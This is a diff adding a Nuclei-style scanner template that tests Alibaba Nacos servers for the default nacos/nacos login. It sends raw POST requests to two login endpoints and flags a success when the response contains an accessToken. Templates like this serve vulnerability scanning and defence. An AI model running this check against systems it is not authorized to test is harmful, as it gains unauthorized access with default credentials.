@@ -1,0 +1,58 @@
+id: nacos-default-login
+name: Alibaba Nacos - Default Login
+author: SleepingBag945
+severity: high
+description: The default username and password for Nacos are both nacos.
+tags:
+- nacos
+- default-login
+- alibaba
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /v1/auth/users/login  HTTP/1.1
+
+    Host: {{Host}}
+
+    User-Agent: Nacos-Server
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username={{username}}&password={{password}}'
+  - 'POST /nacos/v1/auth/users/login  HTTP/1.1
+
+    Host: {{Host}}
+
+    User-Agent: Nacos-Server
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - nacos
+    password:
+    - nacos
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"accessToken":'
+    - '"username":'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
